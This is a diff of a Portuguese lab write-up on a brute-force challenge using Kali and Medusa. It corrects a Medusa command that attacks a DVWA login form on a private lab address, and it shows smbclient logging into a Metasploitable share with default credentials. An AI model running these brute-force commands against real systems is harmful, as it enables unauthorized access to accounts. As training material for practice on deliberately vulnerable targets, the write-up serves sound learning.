@@ -37,7 +37,7 @@ Iremos usar o comandos abaixo para ralizar as tentativas de acesso ao site em qu
 
 medusa -h 192.168.56.105 -U users.txt -P pass.txt -M http
 -m PAGE:'dvwa/login.php'
--m FORM:'username=^USER^&password=^PASS^$Login=login'
+-m FORM:'username=^USER^&password=^PASS^&Login=login'
 -m 'FAIL=Login failed' -t 6
 
 Após a execução do comando, pudemos ver entre as senhas testadas que o usuário admin e a senha password foi válida para acesso ao site.
@@ -61,5 +61,6 @@ Agora iremos testar o acesso ao compartilhamento no host destino com o comando a
 smbclient -L //192.168.222.3 -U msfadmin e posteriormente colocando a senha msfadmin.
 
 desta maneira finalizamos o Desafio de Atack de brut force utilizando Kali + Medusa 
+
 
 
